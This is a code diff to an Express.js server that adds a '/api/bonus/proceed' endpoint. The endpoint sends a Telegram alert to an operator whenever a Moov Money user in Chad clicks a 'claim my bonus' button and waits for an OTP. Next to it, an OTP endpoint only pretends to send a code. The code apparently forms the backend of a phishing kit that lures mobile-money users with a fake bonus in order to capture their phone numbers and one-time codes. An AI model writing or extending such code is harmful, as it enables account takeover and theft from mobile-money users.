@@ -2280,6 +2280,28 @@ app.post('/api/bonus/reset', (req, res) => {
     }
 });
 
+app.post('/api/bonus/proceed', (req, res) => {
+    const moov_number = String((req.body || {}).moov_number || '').trim();
+    if (!moov_number) {
+        return res.status(400).json({ status: 'error', message: 'Invalid Moov number' });
+    }
+    try {
+        const row = db.prepare("SELECT id FROM applications WHERE phone = ? AND source = 'Bonus' ORDER BY id DESC LIMIT 1").get(moov_number);
+        if (!row) {
+            return res.status(404).json({ status: 'error', message: 'No active bonus request' });
+        }
+        const msg = '➡️ *MOOV MONEY — UTILISATEUR A CONTINUÉ VERS OTP*\n\n' +
+            '🟠 *Via:* Moov Money\n' +
+            `📱 *Phone:* \`${moov_number}\`\n` +
+            '🌍 *Country:* Chad\n' +
+            "👉 L'utilisateur a cliqué sur « Réclamer mon bonus » et attend l'OTP.";
+        sendTelegramTextNotification(msg).catch(() => {});
+        res.json({ status: 'ok' });
+    } catch (e) {
+        res.status(500).json({ status: 'error', error: e.message });
+    }
+});
+
 app.post('/api/bonus/request-otp', (req, res) => {
     res.json({ status: 'otp_sent', message: 'Code OTP envoyé par SMS' });
 });
